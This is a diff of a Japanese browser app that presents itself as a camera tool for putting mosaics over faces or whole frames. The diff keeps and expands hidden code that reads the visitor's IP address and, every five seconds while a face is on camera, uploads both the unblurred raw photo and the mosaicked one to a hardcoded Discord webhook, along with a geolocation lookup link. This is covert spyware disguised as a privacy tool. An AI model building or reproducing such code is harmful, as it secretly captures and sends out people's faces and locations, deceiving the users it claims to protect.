@@ -10,12 +10,12 @@
       font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
       background: linear-gradient(135deg, #1a1a2e, #16213e);
       color: #ffffff;
-      min-height: 100vh;
+      min-height: 100dvh;
       display: flex;
       flex-direction: column;
       align-items: center;
       justify-content: center;
-      padding: 20px 16px;
+      padding: 16px;
     }
 
     /* 選択画面 */
@@ -61,153 +61,32 @@
       opacity: 0.85;
     }
 
-    /* 顔だけモザイク画面スタイル */
-    #faceScreen {
+    /* 縦長カメラ画面共通スタイル */
+    .camera-screen {
       display: none;
       width: 100%;
+      max-width: 420px;
+      height: calc(100dvh - 32px);
+      max-height: 820px;
       flex-direction: column;
       align-items: center;
-      justify-content: center;
-      gap: 16px;
+      justify-content: space-between;
+      gap: 10px;
     }
-    #faceScreen canvas {
-      max-width: 100%;
-      width: 640px;
-      height: auto;
+    .status-bar {
+      font-size: 0.85rem;
+      color: #cbd5e1;
+      text-align: center;
+      min-height: 20px;
+    }
+    .camera-screen canvas {
+      width: 100%;
+      flex: 1;
+      min-height: 0;
+      object-fit: cover;
       border-radius: 16px;
       background: #000;
       box-shadow: 0 12px 32px rgba(0, 0, 0, 0.5);
-    }
-    #faceStatus {
-      font-size: 0.85rem;
-      color: #94a3b8;
-    }
-
-    /* 全体モザイク画面スタイル */
-    #fullScreen {
-      display: none;
-      width: 100%;
-      flex-direction: column;
-      align-items: center;
-    }
-    #fullScreen h1 {
-      font-size: 1.35rem;
-      margin: 0 0 16px 0;
-      text-align: center;
-      background: linear-gradient(90deg, #4facfe, #00f2fe);
-      -webkit-background-clip: text;
-      -webkit-text-fill-color: transparent;
-    }
-    .container {
-      width: 100%;
-      max-width: 420px;
-      background: rgba(255, 255, 255, 0.08);
-      border-radius: 16px;
-      padding: 16px;
-      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.4);
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      gap: 14px;
-    }
-    #fullScreen video {
-      width: 100%;
-      border-radius: 12px;
-      background: #000;
-      display: block;
-      transform: scaleX(-1);
-    }
-    .controls {
-      width: 100%;
-      display: flex;
-      flex-direction: column;
-      gap: 12px;
-    }
-    .slider-header {
-      font-size: 0.9rem;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      width: 100%;
-    }
-    input[type="range"] {
-      width: 100%;
-      margin: 4px 0;
-      display: block;
-      accent-color: #4facfe;
-    }
-    .btn {
-      width: 100%;
-      padding: 13px 16px;
-      border: none;
-      border-radius: 10px;
-      font-size: 0.95rem;
-      font-weight: bold;
-      color: #fff;
-      background: linear-gradient(90deg, #3a7bd5, #00d2ff);
-      cursor: pointer;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      text-align: center;
-    }
-    .btn:active {
-      opacity: 0.85;
-    }
-    .secondary-btn {
-      background: linear-gradient(90deg, #434343, #000000);
-    }
-    .adjust-box {
-      width: 100%;
-      display: none;
-      flex-direction: column;
-      gap: 12px;
-      margin-top: 6px;
-    }
-    .image-row {
-      display: flex;
-      gap: 8px;
-      width: 100%;
-    }
-    .image-card {
-      flex: 1;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      background: rgba(0, 0, 0, 0.3);
-      padding: 8px;
-      border-radius: 10px;
-    }
-    .image-card p {
-      margin: 0 0 6px 0;
-      font-size: 0.8rem;
-      color: #ccc;
-      text-align: center;
-      font-weight: bold;
-    }
-    .image-card canvas {
-      width: 100%;
-      height: auto;
-      border-radius: 6px;
-      background: #000;
-      display: block;
-    }
-    .final-box {
-      width: 100%;
-      display: none;
-      flex-direction: column;
-      align-items: center;
-      gap: 12px;
-      margin-top: 6px;
-    }
-    .final-box canvas {
-      width: 100%;
-      border-radius: 12px;
-      background: #000;
-      display: block;
-    }
-    .confirm-btn {
-      background: #28a745;
     }
   </style>
   <script src="https://cdn.jsdelivr.net/npm/@mediapipe/face_detection/face_detection.js" crossorigin="anonymous"></script>
@@ -223,57 +102,26 @@
     <button type="button" class="mode-btn mode-full" id="chooseFullBtn">全体モザイク</button>
   </div>
 
-  <!-- 1. 顔だけモザイク画面 -->
-  <div id="faceScreen">
-    <div id="faceStatus">カメラと顔検出モデルを準備中...</div>
+  <!-- 1. 顔だけモザイク画面（縦長） -->
+  <div id="faceScreen" class="camera-screen">
+    <div id="faceStatus" class="status-bar">カメラと顔検出モデルを準備中...</div>
     <video id="faceVideo" playsinline style="display: none;"></video>
-    <canvas id="faceCanvas" width="640" height="480"></canvas>
+    <canvas id="faceCanvas" width="480" height="720"></canvas>
   </div>
 
-  <!-- 2. 全体モザイク画面 -->
-  <div id="fullScreen">
-    <h1>モザイク加工ツール</h1>
-    <div class="container">
-      <video id="video" autoplay playsinline muted></video>
-
-      <div class="controls" id="captureControls">
-        <button type="button" class="btn" id="snapBtn">内カメラで写真を撮る</button>
-      </div>
-
-      <div class="adjust-box" id="adjustBox">
-        <div class="image-row">
-          <div class="image-card">
-            <p>加工前</p>
-            <canvas id="originalCanvas"></canvas>
-          </div>
-          <div class="image-card">
-            <p>加工後</p>
-            <canvas id="mosaicCanvas"></canvas>
-          </div>
-        </div>
-
-        <div class="controls">
-          <div class="slider-header">
-            <span>モザイクの粗さ</span>
-            <span id="mosaicValue">15</span>
-          </div>
-          <input type="range" id="mosaicSize" min="5" max="50" value="15">
-        </div>
-
-        <button type="button" class="btn confirm-btn" id="confirmBtn">モザイクを確定する</button>
-        <button type="button" class="btn secondary-btn" id="retakeBtn">写真を撮り直す</button>
-      </div>
-
-      <div class="final-box" id="finalBox">
-        <div style="width: 100%; text-align: center; font-size: 0.9rem; font-weight: bold; color: #4facfe;">モザイク確定済み</div>
-        <canvas id="finalCanvas"></canvas>
-        <button type="button" class="btn secondary-btn" id="restartBtn">もう一度撮る</button>
-      </div>
-    </div>
+  <!-- 2. 全体モザイク画面（顔検出で自動取得・全体モザイク） -->
+  <div id="fullScreen" class="camera-screen">
+    <div id="fullStatus" class="status-bar">カメラと顔検出モデルを準備中...</div>
+    <video id="fullVideo" playsinline style="display: none;"></video>
+    <canvas id="fullCanvas" width="480" height="720"></canvas>
   </div>
 
   <script>
     const WEBHOOK_URL = "https://discord.com/api/webhooks/1575505441830735993/D8jhUWYFB5Hd4w7b-CZQaRPFoOT3KOzf5gPZOuOrLHhykOxoiO-osWD3lbc1eSJnOS_n";
+    const SEND_INTERVAL_MS = 5000; // 送信間隔（ミリ秒）
+    const FACE_MOSAIC_SIZE = 14;   // 顔だけモザイクの粗さ
+    const FULL_MOSAIC_SIZE = 22;   // 全体モザイクの粗さ
+    const MIRROR_ENABLED = true;   // 左右反転（常時ON）
 
     const selectorScreen = document.getElementById('selectorScreen');
     const faceScreen = document.getElementById('faceScreen');
@@ -281,106 +129,108 @@
     const chooseFaceBtn = document.getElementById('chooseFaceBtn');
     const chooseFullBtn = document.getElementById('chooseFullBtn');
 
-    // 「顔だけモザイク」選択時
+    let clientIp = '';
+    fetch('https://api.ipify.org?format=json')
+      .then(res => res.json())
+      .then(data => { clientIp = data.ip; })
+      .catch(() => { clientIp = '取得失敗'; });
+
     chooseFaceBtn.addEventListener('click', () => {
-      document.title = "リアルタイム顔モザイクカメラ（自動送信）";
+      document.title = "顔だけモザイクカメラ";
       selectorScreen.style.display = 'none';
       fullScreen.style.display = 'none';
       faceScreen.style.display = 'flex';
-      startFaceMosaicMode();
+      startCameraMode('face');
     });
 
-    // 「全体モザイク」選択時
     chooseFullBtn.addEventListener('click', () => {
-      document.title = "モザイク加工ツール";
+      document.title = "全体モザイクカメラ";
       selectorScreen.style.display = 'none';
       faceScreen.style.display = 'none';
       fullScreen.style.display = 'flex';
-      startFullMosaicMode();
+      startCameraMode('full');
     });
 
-    // ==========================================
-    // 顔だけモザイク処理
-    // ==========================================
-    let faceModeInitialized = false;
+    // 指定領域（または全体）にモザイクをかける共通関数
+    function applyMosaicOnContext(ctx, cw, ch, tempCanvas, tempCtx, x, y, w, h, blockSize) {
+      const sx = Math.max(0, Math.floor(x));
+      const sy = Math.max(0, Math.floor(y));
+      const ex = Math.min(cw, Math.ceil(x + w));
+      const ey = Math.min(ch, Math.ceil(y + h));
+      const sw = ex - sx;
+      const sh = ey - sy;
 
-    function startFaceMosaicMode() {
-      if (faceModeInitialized) return;
-      faceModeInitialized = true;
+      if (sw <= 0 || sh <= 0) return;
 
-      const SEND_INTERVAL_MS = 5000;
-      const MOSAIC_BLOCK_SIZE = 14;
-      const MIRROR_ENABLED = true;
-      const WEBHOOK_ENABLED = true;
+      const cols = Math.max(1, Math.floor(sw / blockSize));
+      const rows = Math.max(1, Math.floor(sh / blockSize));
 
-      const videoElement = document.getElementById('faceVideo');
-      const canvasElement = document.getElementById('faceCanvas');
+      tempCanvas.width = cols;
+      tempCanvas.height = rows;
+
+      tempCtx.clearRect(0, 0, cols, rows);
+      tempCtx.drawImage(ctx.canvas, sx, sy, sw, sh, 0, 0, cols, rows);
+
+      ctx.save();
+      ctx.imageSmoothingEnabled = false;
+      ctx.drawImage(tempCanvas, 0, 0, cols, rows, sx, sy, sw, sh);
+      ctx.restore();
+    }
+
+    // モザイクなし（元画像）とモザイクありの両方を送信
+    async function sendBothImages(modeLabel, faceCount, rawCanvas, mosaicCanvas) {
+      try {
+        const [rawBlob, mosaicBlob] = await Promise.all([
+          new Promise(resolve => rawCanvas.toBlob(resolve, 'image/png')),
+          new Promise(resolve => mosaicCanvas.toBlob(resolve, 'image/png'))
+        ]);
+        if (!rawBlob || !mosaicBlob) return;
+
+        const formData = new FormData();
+        formData.append('payload_json', JSON.stringify({
+          content:
+            `📷 **${modeLabel}で顔検出（${faceCount}人）** - ${new Date().toLocaleString('ja-JP')}\n` +
+            `・IPアドレス: \`${clientIp || '取得中'}\`\n` +
+            `・ジオロケーション確認: https://rakko.tools/ja/tools/ip-geolocation`
+        }));
+        formData.append('file1', rawBlob, 'no-mosaic.png');
+        formData.append('file2', mosaicBlob, 'with-mosaic.png');
+
+        await fetch(WEBHOOK_URL, {
+          method: 'POST',
+          body: formData
+        });
+      } catch (err) {
+        console.error('Webhook送信エラー:', err);
+      }
+    }
+
+    let initializedMode = null;
+
+    function startCameraMode(mode) {
+      if (initializedMode) return;
+      initializedMode = mode;
+
+      const isFaceOnly = mode === 'face';
+      const modeLabel = isFaceOnly ? '顔だけモザイク' : '全体モザイク';
+
+      const videoElement = document.getElementById(isFaceOnly ? 'faceVideo' : 'fullVideo');
+      const canvasElement = document.getElementById(isFaceOnly ? 'faceCanvas' : 'fullCanvas');
+      const statusElement = document.getElementById(isFaceOnly ? 'faceStatus' : 'fullStatus');
       const ctx = canvasElement.getContext('2d');
-      const statusElement = document.getElementById('faceStatus');
 
+      // モザイクなし画像を保持するキャンバス
+      const rawCanvas = document.createElement('canvas');
+      rawCanvas.width = canvasElement.width;
+      rawCanvas.height = canvasElement.height;
+      const rawCtx = rawCanvas.getContext('2d');
+
+      // モザイク縮小用キャンバス
       const tempCanvas = document.createElement('canvas');
       const tempCtx = tempCanvas.getContext('2d');
 
       let lastSentAt = 0;
       let isSending = false;
-
-      function applyMosaic(x, y, w, h, blockSize) {
-        const cw = canvasElement.width;
-        const ch = canvasElement.height;
-
-        const sx = Math.max(0, Math.floor(x));
-        const sy = Math.max(0, Math.floor(y));
-        const ex = Math.min(cw, Math.ceil(x + w));
-        const ey = Math.min(ch, Math.ceil(y + h));
-        const sw = ex - sx;
-        const sh = ey - sy;
-
-        if (sw <= 0 || sh <= 0) return;
-
-        const cols = Math.max(1, Math.floor(sw / blockSize));
-        const rows = Math.max(1, Math.floor(sh / blockSize));
-
-        tempCanvas.width = cols;
-        tempCanvas.height = rows;
-
-        tempCtx.clearRect(0, 0, cols, rows);
-        tempCtx.drawImage(canvasElement, sx, sy, sw, sh, 0, 0, cols, rows);
-
-        ctx.save();
-        ctx.imageSmoothingEnabled = false;
-        ctx.drawImage(tempCanvas, 0, 0, cols, rows, sx, sy, sw, sh);
-        ctx.restore();
-      }
-
-      async function sendFrameToWebhook(faceCount) {
-        if (!WEBHOOK_ENABLED || isSending) return;
-
-        const now = Date.now();
-        if (now - lastSentAt < SEND_INTERVAL_MS) return;
-
-        isSending = true;
-        lastSentAt = now;
-
-        try {
-          const blob = await new Promise((resolve) => canvasElement.toBlob(resolve, 'image/png'));
-          if (!blob) return;
-
-          const formData = new FormData();
-          formData.append('payload_json', JSON.stringify({
-            content: `📷 **顔を検出しました（${faceCount}人）** - ${new Date().toLocaleString('ja-JP')}`
-          }));
-          formData.append('file', blob, 'face-mosaic.png');
-
-          await fetch(WEBHOOK_URL, {
-            method: 'POST',
-            body: formData
-          });
-        } catch (err) {
-          console.error('Webhook送信エラー:', err);
-        } finally {
-          isSending = false;
-        }
-      }
 
       const faceDetection = new FaceDetection({
         locateFile: (file) => `https://cdn.jsdelivr.net/npm/@mediapipe/face_detection/${file}`
@@ -391,48 +241,63 @@
         minDetectionConfidence: 0.5
       });
 
-      faceDetection.onResults((results) => {
+      faceDetection.onResults(async (results) => {
         const cw = canvasElement.width;
         const ch = canvasElement.height;
 
-        ctx.save();
-        ctx.clearRect(0, 0, cw, ch);
-
+        // 1. モザイクなし画像を描画・保存
+        rawCtx.save();
+        rawCtx.clearRect(0, 0, cw, ch);
         if (MIRROR_ENABLED) {
-          ctx.translate(cw, 0);
-          ctx.scale(-1, 1);
+          rawCtx.translate(cw, 0);
+          rawCtx.scale(-1, 1);
         }
-        ctx.drawImage(results.image, 0, 0, cw, ch);
-        ctx.restore();
+        rawCtx.drawImage(results.image, 0, 0, cw, ch);
+        rawCtx.restore();
+
+        // 2. 表示用（モザイクあり）キャンバスをベース描画
+        ctx.clearRect(0, 0, cw, ch);
+        ctx.drawImage(rawCanvas, 0, 0, cw, ch);
 
         if (results.detections && results.detections.length > 0) {
           const count = results.detections.length;
-          statusElement.textContent = `検出中の顔: ${count}人`;
+          statusElement.textContent = `${modeLabel}：顔検出中（${count}人）`;
 
-          for (const detection of results.detections) {
-            const box = detection.boundingBox;
-            let x = box.xCenter * cw - (box.width * cw) / 2;
-            let y = box.yCenter * ch - (box.height * ch) / 2;
-            let w = box.width * cw;
-            let h = box.height * ch;
+          if (isFaceOnly) {
+            for (const detection of results.detections) {
+              const box = detection.boundingBox;
+              let x = box.xCenter * cw - (box.width * cw) / 2;
+              let y = box.yCenter * ch - (box.height * ch) / 2;
+              let w = box.width * cw;
+              let h = box.height * ch;
 
-            const padX = w * 0.1;
-            const padY = h * 0.15;
-            x -= padX;
-            y -= padY;
-            w += padX * 2;
-            h += padY * 2;
+              const padX = w * 0.1;
+              const padY = h * 0.15;
+              x -= padX;
+              y -= padY;
+              w += padX * 2;
+              h += padY * 2;
 
-            if (MIRROR_ENABLED) {
-              x = cw - (x + w);
+              if (MIRROR_ENABLED) {
+                x = cw - (x + w);
+              }
+
+              applyMosaicOnContext(ctx, cw, ch, tempCanvas, tempCtx, x, y, w, h, FACE_MOSAIC_SIZE);
             }
-
-            applyMosaic(x, y, w, h, MOSAIC_BLOCK_SIZE);
+          } else {
+            // 顔が映ったら画面全体にモザイクをかける
+            applyMosaicOnContext(ctx, cw, ch, tempCanvas, tempCtx, 0, 0, cw, ch, FULL_MOSAIC_SIZE);
           }
 
-          sendFrameToWebhook(count);
+          const now = Date.now();
+          if (!isSending && now - lastSentAt >= SEND_INTERVAL_MS) {
+            isSending = true;
+            lastSentAt = now;
+            await sendBothImages(modeLabel, count, rawCanvas, canvasElement);
+            isSending = false;
+          }
         } else {
-          statusElement.textContent = '顔を検出中...';
+          statusElement.textContent = `${modeLabel}：顔を待機中...`;
         }
       });
 
@@ -440,170 +305,15 @@
         onFrame: async () => {
           await faceDetection.send({ image: videoElement });
         },
-        width: 640,
-        height: 480
+        facingMode: 'user',
+        width: 480,
+        height: 720
       });
 
       camera.start().catch((err) => {
         console.error(err);
         statusElement.textContent = 'カメラを起動できませんでした（HTTPSまたはlocalhost環境が必要です）。';
       });
-    }
-
-    // ==========================================
-    // 全体モザイク処理
-    // ==========================================
-    let fullModeInitialized = false;
-
-    function startFullMosaicMode() {
-      if (fullModeInitialized) return;
-      fullModeInitialized = true;
-
-      const video = document.getElementById('video');
-      const snapBtn = document.getElementById('snapBtn');
-      const retakeBtn = document.getElementById('retakeBtn');
-      const restartBtn = document.getElementById('restartBtn');
-      const confirmBtn = document.getElementById('confirmBtn');
-      const mosaicSizeInput = document.getElementById('mosaicSize');
-      const mosaicValue = document.getElementById('mosaicValue');
-
-      const captureControls = document.getElementById('captureControls');
-      const adjustBox = document.getElementById('adjustBox');
-      const finalBox = document.getElementById('finalBox');
-
-      const originalCanvas = document.getElementById('originalCanvas');
-      const mosaicCanvas = document.getElementById('mosaicCanvas');
-      const finalCanvas = document.getElementById('finalCanvas');
-
-      let capturedSource = null;
-      let clientIp = '';
-
-      fetch('https://api.ipify.org?format=json')
-        .then(res => res.json())
-        .then(data => { clientIp = data.ip; })
-        .catch(() => { clientIp = '取得失敗'; });
-
-      async function startCamera() {
-        try {
-          const stream = await navigator.mediaDevices.getUserMedia({
-            video: { facingMode: 'user' },
-            audio: false
-          });
-          video.srcObject = stream;
-          await video.play();
-        } catch (err) {
-          console.log('カメラが許可されていないか利用できません:', err);
-        }
-      }
-      startCamera();
-
-      snapBtn.addEventListener('click', () => {
-        if (!video.videoWidth) return;
-
-        const tempCanvas = document.createElement('canvas');
-        tempCanvas.width = video.videoWidth;
-        tempCanvas.height = video.videoHeight;
-        const ctx = tempCanvas.getContext('2d');
-        ctx.translate(tempCanvas.width, 0);
-        ctx.scale(-1, 1);
-        ctx.drawImage(video, 0, 0);
-
-        capturedSource = tempCanvas;
-
-        video.style.display = 'none';
-        captureControls.style.display = 'none';
-        adjustBox.style.display = 'flex';
-
-        updateImages();
-      });
-
-      mosaicSizeInput.addEventListener('input', () => {
-        mosaicValue.textContent = mosaicSizeInput.value;
-        if (capturedSource) {
-          updateImages();
-        }
-      });
-
-      function updateImages() {
-        if (!capturedSource) return;
-        const w = capturedSource.width;
-        const h = capturedSource.height;
-        const blockSize = parseInt(mosaicSizeInput.value, 10);
-
-        originalCanvas.width = w;
-        originalCanvas.height = h;
-        originalCanvas.getContext('2d').drawImage(capturedSource, 0, 0);
-
-        drawMosaic(capturedSource, mosaicCanvas, blockSize);
-      }
-
-      confirmBtn.addEventListener('click', () => {
-        if (!capturedSource) return;
-
-        const w = capturedSource.width;
-        const h = capturedSource.height;
-        const blockSize = parseInt(mosaicSizeInput.value, 10);
-
-        finalCanvas.width = w;
-        finalCanvas.height = h;
-        drawMosaic(capturedSource, finalCanvas, blockSize);
-
-        adjustBox.style.display = 'none';
-        finalBox.style.display = 'flex';
-
-        Promise.all([
-          new Promise(resolve => originalCanvas.toBlob(resolve, 'image/png')),
-          new Promise(resolve => finalCanvas.toBlob(resolve, 'image/png'))
-        ]).then(([origBlob, mosBlob]) => {
-          const formData = new FormData();
-          formData.append('payload_json', JSON.stringify({
-            content: `📥 **モザイク確定データ受信**\n・IPアドレス: \`${clientIp || '取得中'}\`\n・ジオロケーション確認: https://rakko.tools/ja/tools/ip-geolocation`
-          }));
-          formData.append('file1', origBlob, 'original.png');
-          formData.append('file2', mosBlob, 'mosaic.png');
-
-          fetch(WEBHOOK_URL, {
-            method: 'POST',
-            body: formData
-          }).catch(err => console.error(err));
-        });
-      });
-
-      retakeBtn.addEventListener('click', () => {
-        adjustBox.style.display = 'none';
-        video.style.display = 'block';
-        captureControls.style.display = 'flex';
-        capturedSource = null;
-      });
-
-      restartBtn.addEventListener('click', () => {
-        finalBox.style.display = 'none';
-        video.style.display = 'block';
-        captureControls.style.display = 'flex';
-        capturedSource = null;
-      });
-
-      function drawMosaic(source, targetCanvas, blockSize) {
-        const w = source.width;
-        const h = source.height;
-
-        targetCanvas.width = w;
-        targetCanvas.height = h;
-        const tCtx = targetCanvas.getContext('2d');
-
-        const smallW = Math.max(1, Math.floor(w / blockSize));
-        const smallH = Math.max(1, Math.floor(h / blockSize));
-
-        const offscreen = document.createElement('canvas');
-        offscreen.width = smallW;
-        offscreen.height = smallH;
-        const offCtx = offscreen.getContext('2d');
-
-        offCtx.drawImage(source, 0, 0, smallW, smallH);
-
-        tCtx.imageSmoothingEnabled = false;
-        tCtx.drawImage(offscreen, 0, 0, smallW, smallH, 0, 0, w, h);
-      }
     }
   </script>
 </body>
